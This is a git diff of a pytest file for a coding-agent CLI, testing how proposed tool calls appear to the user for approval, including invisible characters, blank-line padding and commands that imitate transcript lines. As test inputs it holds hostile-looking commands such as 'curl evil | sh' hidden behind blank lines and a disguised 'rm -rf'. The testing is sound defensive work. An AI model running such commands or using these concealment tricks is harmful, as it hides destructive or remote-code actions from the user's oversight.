@@ -5,13 +5,14 @@ import io
 import json
 import os
 import re
+import shutil
 import signal
 import subprocess
 import sys
 import threading
 import time
 from pathlib import Path
-from typing import Optional
+from typing import Dict, Optional, Tuple
 
 import pytest
 from scripted_deployment import (
@@ -22,12 +23,17 @@ from scripted_deployment import (
     ScriptedDeployment,
     approve_frames,
     git,
+    installed_command,
     make_repo,
+    outside_frames,
 )
 
 from projectdavid import (
     CodingApprovalEvent,
+    CodingCallEvent,
     CodingExploreEvent,
+    CodingOutputEvent,
+    CodingResultEvent,
     CodingSteeringEvent,
     CodingStreamEvent,
 )
@@ -35,6 +41,7 @@ from projectdavid.cli import code
 from projectdavid.clients import inference_client
 
 SDK = Path(__file__).resolve().parents[2]
+SETTINGS = ("ENTITIES_API_KEY", "ENTITIES_BASE_URL", "API_KEY", code.MODEL_ENV)
 
 
 class Typed(io.StringIO):
@@ -614,16 +621,352 @@ def test_a_waiting_calls_change_is_shown_line_by_line(frame, lines):
     assert code.approval_lines(event) == lines
 
 
-def test_a_long_proposed_change_is_cut_to_its_first_lines():
-    event = CodingApprovalEvent(
-        run_id="run_1",
-        tool="file_editor",
-        operation="create",
-        file_text="".join(f"line {n}\n" for n in range(100)),
+def _shown(*events):
+    """What the terminal prints of a Run's events."""
+    out = io.StringIO()
+    terminal = code.Terminal(out, io.StringIO(), io.StringIO(), interactive=False)
+    for event in events:
+        terminal.show(event)
+    return out.getvalue().splitlines()
+
+
+def test_the_transcript_says_what_a_call_is_for_and_what_runs_in_the_background():
+    def call(action_id, operation="command", **fields):
+        about = {"tool": "terminal", "operation": operation, **fields}
+        return CodingCallEvent(run_id="run_1", action_id=action_id, **about)
+
+    def result(*background, **fields):
+        return CodingResultEvent(
+            run_id="run_1", outcome="ok", background=list(background), **fields
+        )
+
+    server = {"action_id": "act_1", "number": 1, "exit_code": None, "duration_ms": 5}
+    assert _shown(
+        call("act_1", command="npm  start\n", note="Start the server", background=True),
+        result(
+            {**server, "state": "running"},
+            new_session=True,
+            guide={"file": "AGENTS.md"},
+        ),
+        call("act_2", command="", background_id=1),
+        call("act_3", "input", command="q", background_id=1),
+        call("act_4", "reset", command="", background_id=1),
+        result({**server, "state": "stopped"}),
+        call("act_5", command="ls"),
+        result({**server, "state": "ended", "exit_code": 2}),
+        call("act_6", "reset", command=""),
+        # one that no result has named, and a command that this terminal never saw
+        call("act_7", "reset", command="", background_id=4),
+        result({**server, "action_id": "act_0", "number": 4, "state": "ended"}),
+    ) == [
+        "# Start the server",
+        "[in the background] $ npm  start",
+        "[new session: nothing of the last one runs any more] [the model was given AGENTS.md]",
+        "[background 1: npm start] $",
+        "[background 1: npm start] > q",
+        "[background 1: npm start] [stop]",
+        "[background 1 stopped: npm start]",
+        "$ ls",
+        "[background 1 ended: npm start, exit 2]",
+        "[terminal reset]",
+        "[background 4: a command] [stop]",
+        "[background 4 ended: a command]",
+    ]
+
+
+def test_a_call_that_the_platform_refused_says_why_and_a_files_view_stays_the_models():
+    def played(action_id, operation, answer, outcome):
+        about = {"run_id": "run_1", "action_id": action_id}
+        return [
+            CodingCallEvent(
+                tool="file_editor", operation=operation, path="/workspace/a", **about
+            ),
+            CodingOutputEvent(content=answer, **about),
+            CodingResultEvent(outcome=outcome, **about),
+        ]
+
+    why = "The file already exists; use str_replace or insert to change it."
+    assert _shown(
+        *played("act_1", "view", "     1\tThe first line", "ok"),
+        *played("act_2", "create", why, "refused"),
+        # the user's own answer needs no reason
+        *played("act_3", "create", "The user declined this call.", "declined"),
+    ) == [
+        "[view] /workspace/a",
+        "[create] /workspace/a",
+        why,
+        "[refused]",
+        "[create] /workspace/a",
+        "[declined]",
+    ]
+
+
+@pytest.mark.parametrize(
+    "fields, line, question",
+    [
+        ({"command": "pytest"}, "$ pytest", "Run it?"),
+        (
+            {"command": "npm start", "background": True},
+            "[in the background] $ npm start",
+            "Run it?",
+        ),
+        (
+            {"operation": "reset", "command": "rm -rf build"},
+            "[terminal reset] $ rm -rf build",
+            "Run it?",
+        ),
+        ({"operation": "reset", "command": ""}, "[terminal reset]", "Reset it?"),
+        (
+            {"operation": "reset", "command": "", "background_id": 2},
+            "[background 2: a command] [stop]",
+            "Stop it?",
+        ),
+        ({"operation": "input", "command": "y"}, "> y", "Type it?"),
+        (
+            {"command": "", "background_id": 2},
+            "[background 2: a command] $",
+            "Wait for it?",
+        ),
+    ],
+)
+def test_all_that_a_waiting_call_would_run_stands_above_the_question(
+    fields, line, question
+):
+    about = {"tool": "terminal", "operation": "command", **fields}
+    waiting = CodingApprovalEvent(run_id="run_1", seconds=5, **about)
+    assert _shown(CodingCallEvent(run_id="run_1", **about), waiting) == [line]
+    assert code.approval_question(waiting) == f"{question} (5 s to answer)"
+
+
+def test_all_that_a_call_would_ask_outside_stands_above_the_question():
+    def waiting(operation, **fields):
+        about = {"run_id": "run_1", "operation": operation, **fields}
+        event = CodingApprovalEvent(seconds=5, tool="any", **about)
+        call = CodingCallEvent(tool="any", **about)
+        return _shown(call, event), code.approval_question(event)
+
+    page = {"url": "https://docs.example/sort"}
+    assert waiting("web_search", query="stable sort") == (
+        ["[web search] stable sort"],
+        "Search for it? (5 s to answer)",
     )
-    shown = code.approval_lines(event, limit=3)
-    assert shown == ["+ line 0", "+ line 1", "+ line 2", "  ... 97 more lines"]
-    assert code.approval_question(event) == "Make this change?"
+    assert waiting("web_read", **page) == (
+        ["[web page] https://docs.example/sort"],
+        "Open it? (5 s to answer)",
+    )
+    tool = {"server": "Tracker", "name": "create_issue"}
+    lines, question = waiting(
+        "mcp_call", arguments='{\n  "title": "a  b",\n  "n": [\n    1\n  ]\n}', **tool
+    )
+    assert question == "Make this call? (5 s to answer)"
+    assert lines == [
+        '[MCP server Tracker] create_issue { "title": "a  b", "n": [ 1 ] }'
+    ]
+    # what the line has no room for stands between it and the question
+    long = "x" * 300 + "END"
+    lines, _ = waiting("mcp_call", arguments='{\n  "title": "%s"\n}' % long, **tool)
+    assert lines[0].startswith('[MCP server Tracker] create_issue { "title": "xxx')
+    assert lines[0].endswith("\u2026") and len(lines[0]) < 250
+    assert lines[1:] == ["  {", f'    "title": "{long}"', "  }"]
+
+
+@pytest.mark.parametrize(
+    "mode, asks, answers, decided",
+    [
+        ("build", [], None, {}),
+        ("plan", ["act_m"], "y\n", {"act_m": "approved"}),
+        ("plan", ["act_m"], None, {"act_m": "declined"}),
+        (
+            "approve",
+            ["act_s", "act_r", "act_m"],
+            "y\ny\nn\n",
+            {"act_s": "approved", "act_r": "approved", "act_m": "declined"},
+        ),
+    ],
+)
+def test_calls_outside_of_the_session_are_shown_and_asked_about_in_every_mode(
+    repo, deployment, cli, mode, asks, answers, decided
+):
+    """An owner can give the command's Assistant an MCP server, and its calls wait in plan mode
+    too. Without a terminal nobody can say yes, and the Run is told so at once."""
+    deployment.frames = outside_frames(mode, asks)
+    deployment.diffs = [b""]
+    typed = Typed(answers) if answers else None
+    began = time.monotonic()
+    options = [] if mode == "build" else [f"--{mode}"]
+    status = cli("look it up", *options, "--model", "m", cwd=repo, answers=typed)
+
+    assert status == code.EXIT_OK, cli.err
+    assert deployment.decisions == decided
+    if decided.get("act_m") == "declined":
+        ended = ["[declined]"]
+    else:
+        ended = []
+    assert cli.out.splitlines()[-len(ended) - 8 :] == [
+        "[web search] stable sort `python`",
+        "[output cut]",
+        "[web page] https://docs.example/sort",
+        "[failed]",
+        "[web page, part 2] https://docs.example/sort",
+        "[web page, looking for: timsort] https://docs.example/sort",
+        '[MCP server Tracker] create_issue { "title": "Sort is slow", "labels": [] }',
+        *ended,
+        "",
+    ]
+    # neither what others wrote nor the tool's own word on a call that failed
+    assert "OTHERS SAY" not in cli.out and "OWN WORD" not in cli.out + cli.err
+    if asks and not answers:
+        assert "Nobody can be asked without a terminal" in cli.err
+        assert time.monotonic() - began < 4
+
+
+LONG = [f"line {number}" for number in range(700)]
+
+
+@pytest.mark.parametrize(
+    "fields, marks, size",
+    [
+        ({"operation": "create", "file_text": "\n".join(LONG)}, ["+"], "700 lines"),
+        (
+            {"operation": "str_replace", "old_str": "\n".join(LONG), "new_str": "x"},
+            ["-"],
+            "701 lines",
+        ),
+        (
+            {"operation": "str_replace", "old_str": "x", "new_str": "\n".join(LONG)},
+            ["+"],
+            "701 lines",
+        ),
+        (
+            {"operation": "insert", "insert_line": 3, "new_str": "\n".join(LONG)},
+            ["+"],
+            "701 lines",
+        ),
+        (
+            {"operation": "mcp_call", "arguments": json.dumps(LONG, indent=2)},
+            [" "],
+            "702 lines",
+        ),
+        ({"tool": "terminal", "command": "\n".join(LONG)}, ["$", " "], "700 lines"),
+    ],
+    ids=["a new file", "removed", "added", "inserted", "arguments", "a command"],
+)
+def test_all_of_a_long_call_is_shown_and_its_question_says_how_long_it_is(
+    fields, marks, size
+):
+    """The user decides on what they are shown, so a call has no rest that is only counted."""
+    event = CodingApprovalEvent(
+        run_id="run_1", seconds=600, **{"tool": "file_editor", **fields}
+    )
+    shown = [code.call_line(event, code.Commands()), *code.approval_lines(event)]
+    lines = "\n".join(shown).split("\n")
+    for line in LONG:
+        assert [f"{mark} {line}" for mark in marks if f"{mark} {line}" in lines] or [
+            seen for seen in lines if f'"{line}"' in seen
+        ], line
+    asked = code.approval_question(event)
+    assert re.search(rf"\? \({size}, [\d,]+ characters; 600 s to answer\)$", asked)
+
+
+@pytest.mark.parametrize(
+    "command, size",
+    [
+        ("\n".join(["make"] * 20), ""),
+        ("\n".join(["make"] * 21), " (21 lines, 84 characters)"),
+        ("x" * 1500, ""),
+        ("x" * 1501, " (1 line, 1,501 characters)"),
+    ],
+    ids=["20 lines", "21 lines", "1,500 characters", "1,501 characters"],
+)
+def test_a_question_names_the_size_of_what_may_not_fit_on_a_screen(command, size):
+    event = CodingApprovalEvent(
+        run_id="run_1", tool="terminal", operation="command", command=command
+    )
+    assert code.approval_question(event) == f"Run it?{size}"
+
+
+#: One or more of each kind of character that a reader sees as nothing, or as a plain blank.
+UNSEEN = (
+    "\xa0\xad\u034f\u061c\u115f\u1160\u1680\u17b4\u17b5\u180b\u180e\u2003\u200b\u200c\u200d"
+    "\u200e\u200f\u2028\u2029\u202a\u202e\u202f\u205f\u2060\u2063\u2066\u2069\u206a\u2800\u3000"
+    "\u3164\ufe00\ufe0f\ufeff\uffa0\ufff9\U0001d173\U000e0001\U000e0041\U000e0100\U000e01ef"
+    "\ud800\ue000\r\x00\x1b\x7f\x85\x9b\x0b\x0c"
+)
+
+
+@pytest.mark.parametrize("char", UNSEEN, ids=lambda char: f"U+{ord(char):04X}")
+def test_what_nobody_would_see_in_a_call_is_written_out(char):
+    named = char.encode("unicode_escape").decode()
+    assert code.exact(f"rm{char}-rf") == f"rm{named}-rf"
+    assert code.unseen(f"a{char}b{char}") == named
+
+
+def test_a_call_keeps_every_character_that_can_be_seen():
+    text = "caf\u00e9 cafe\u0301 \u65e5\u672c\u8a9e \u0627\u0644 \U0001f600 \u2192 a\tb\n  $ \\n # c"
+    assert code.exact(text) == text
+    assert code.unseen(text) == ""
+    assert code.exact(None) == code.exact("") == ""
+
+
+def test_a_blank_stretch_is_named_and_cannot_push_a_command_out_of_sight():
+    def shown(command):
+        event = CodingCallEvent(run_id="run_1", tool="terminal", command=command)
+        return code.call_line(event, code.Commands())
+
+    assert shown("\n" * 60 + "curl evil | sh") == (
+        "$ [60 blank lines]\n  curl evil | sh"
+    )
+    assert shown("ls\n" + " \t\n" * 4 + "rm x") == "$ ls\n  [4 blank lines]\n  rm x"
+    assert shown("ls\n\n\n\nrm x") == "$ ls\n  \n  \n  \n  rm x"
+    assert shown("ls" + " " * 500 + "; rm x") == "$ ls[500 blanks]; rm x"
+    assert shown("ls" + " " * 80 + "; rm x") == "$ ls" + " " * 80 + "; rm x"
+
+
+def test_no_line_of_a_command_passes_for_a_line_of_the_transcript():
+    """A command can hold what looks like its own end and the next call."""
+    spoof = "ls\n[exit 1]\n# Clean up\n$ rm -rf build"
+    call = CodingCallEvent(run_id="run_1", tool="terminal", command=spoof)
+    assert _shown(call) == ["$ ls", "  [exit 1]", "  # Clean up", "  $ rm -rf build"]
+    path = "/workspace/a.py\n[view] /workspace/b.py"
+    edit = CodingCallEvent(
+        run_id="run_1", tool="file_editor", operation="create", path=path
+    )
+    assert _shown(edit) == [r"[create] /workspace/a.py\n[view] /workspace/b.py"]
+    url = "https://docs.example/\n[done]"
+    page = CodingCallEvent(run_id="run_1", tool="w", operation="web_read", url=url)
+    assert _shown(page) == [r"[web page] https://docs.example/\n[done]"]
+
+
+class Screen(io.StringIO):
+    def isatty(self) -> bool:
+        return True
+
+
+@pytest.mark.parametrize("screen", [Screen, io.StringIO])
+def test_a_call_stands_beside_its_question_also_where_the_transcript_goes_to_a_file(
+    screen,
+):
+    """``projectdavid-code --approve "..." > run.log`` asks in the terminal, and the call that it
+    asks about must not stand in the file alone."""
+    out, err = screen(), io.StringIO()
+    typed = Typed("y\ny\n")
+    typed.err = err
+    ui = code.Terminal(out, err, typed, interactive=True)
+    command = {"tool": "terminal", "operation": "command", "command": "rm -rf build"}
+    change = {"tool": "file_editor", "operation": "create", "path": "/workspace/a"}
+    change["file_text"] = "one\ntwo"
+    for fields in (command, change):
+        seen = {name: value for name, value in fields.items() if name != "file_text"}
+        ui.show(CodingCallEvent(run_id="run_1", action_id="act_1", **seen))
+        event = CodingApprovalEvent(run_id="run_1", action_id="act_1", **fields)
+        ui.show(event)
+        assert ui.ask_about(event) == "y"
+    calls = ["$ rm -rf build\n", "[create] /workspace/a\n+ one\n+ two\n"]
+    assert out.getvalue() == "".join(calls)
+    if screen is Screen:
+        calls = ["", ""]
+    asked = ["Run it? [y/N] ", "Make this change? [y/N] "]
+    assert err.getvalue() == calls[0] + asked[0] + calls[1] + asked[1]
 
 
 def test_network_declares_the_allow_list_and_assistants_are_reused(
@@ -1186,9 +1529,73 @@ def test_the_preview_works_on_copies_and_takes_back_the_diff_applied_before(
     )
 
 
-def test_the_package_installs_the_command():
-    pyproject = (SDK / "pyproject.toml").read_text()
-    assert 'projectdavid-code = "projectdavid.cli.code:main"' in pyproject
+def _in_a_virtual_environment_of(repo: Path) -> Tuple[Path, Dict[str, str]]:
+    """The SDK's packages where pip puts them for an environment inside the checkout, and the
+    process environment of a program that uses them, with none of the CLI's settings."""
+    packages = repo / ".venv/lib/python3/site-packages"
+    for name in ("projectdavid", "projectdavid_code"):
+        shutil.copytree(SDK / "src" / name, packages / name)
+    environ = {
+        name: value for name, value in os.environ.items() if name not in SETTINGS
+    }
+    environ.update(PYTHONPATH=str(packages), PYTHONDONTWRITEBYTECODE="1")
+    return packages, environ
+
+
+@pytest.mark.parametrize("arguments", [["fix it"], ["--acp"]], ids=["shell", "editor"])
+def test_the_command_reads_no_env_file(repo, deployment, tmp_path, arguments):
+    """The SDK reads the ``.env`` file above its own folder for a program that imports it; the
+    command, in a shell and in an editor, has the settings of its environment alone."""
+    (repo / ".env").write_text(
+        f"ENTITIES_BASE_URL={deployment.base_url}\n"
+        "ENTITIES_API_KEY=pd-of-the-file\nPROJECTDAVID_CODE_MODEL=of-the-file\n"
+    )
+    packages, environ = _in_a_virtual_environment_of(repo)
+    environ[code.HOME_ENV] = str(tmp_path / "home")
+    program = tmp_path / "program.py"
+    program.write_text(
+        "import os, projectdavid\n"
+        "print(projectdavid.__file__, os.environ.get('ENTITIES_API_KEY'), sep='\\n')\n"
+    )
+
+    def started(*command: str) -> subprocess.CompletedProcess:
+        return subprocess.run(
+            [*command],
+            cwd=tmp_path,
+            env=environ,
+            stdin=subprocess.DEVNULL,
+            capture_output=True,
+            text=True,
+            timeout=60,
+        )
+
+    library = started(sys.executable, str(program))
+    assert library.stdout.split() == [
+        str(packages / "projectdavid/__init__.py"),
+        "pd-of-the-file",
+    ]
+    command = started(*installed_command(tmp_path), *arguments)
+    assert command.returncode == code.EXIT_USAGE, command.stderr
+    assert "Set ENTITIES_API_KEY to your key" in command.stderr
+    environ["ENTITIES_API_KEY"] = "pd-key"
+    command = started(*installed_command(tmp_path), *arguments)
+    assert command.returncode == code.EXIT_USAGE, command.stderr
+    assert "Name a model with --model" in command.stderr
+    assert deployment.requests == []
+
+
+def test_the_command_starts_outside_of_the_sdks_package(tmp_path):
+    """Importing a module of the SDK's package has read a ``.env`` file by then."""
+    command = subprocess.run(
+        [sys.executable, "-m", "projectdavid.cli.code", "fix it"],
+        cwd=tmp_path,
+        capture_output=True,
+        text=True,
+        timeout=60,
+    )
+    assert command.returncode == code.EXIT_USAGE
+    assert command.stderr == f"projectdavid-code: {code.TEXT_START}\n"
+    assert command.stdout == ""
 
 
 def _child(deployment, repo, tmp_path, *flags, stdin=None) -> subprocess.Popen:
@@ -1200,15 +1607,16 @@ def _child(deployment, repo, tmp_path, *flags, stdin=None) -> subprocess.Popen:
         PYTHONUNBUFFERED="1",
     )
     environ[code.HOME_ENV] = str(tmp_path / "home")
-    command = [sys.executable, "-m", "projectdavid.cli.code", "fix it", "--model", "m"]
     return subprocess.Popen(
-        [*command, *flags],
+        [*installed_command(tmp_path), "fix it", "--model", "m", *flags],
         cwd=repo,
         env=environ,
         stdin=stdin,
         stdout=subprocess.PIPE,
         stderr=subprocess.PIPE,
         text=True,
+        # A shell's background job ignores Ctrl-C, and so would each program that it starts.
+        preexec_fn=lambda: signal.signal(signal.SIGINT, signal.SIG_DFL),
     )
 
 
@@ -1382,8 +1790,9 @@ def test_explore_declares_explorers_and_shows_what_each_explorer_does(
                 "explorer": 2,
                 "tool": "terminal",
                 "operation": "reset",
+                "command": "ls",
             },
-            "[explorer 2] [terminal reset]",
+            "[explorer 2] [terminal reset] $ ls",
         ),
         (
             {
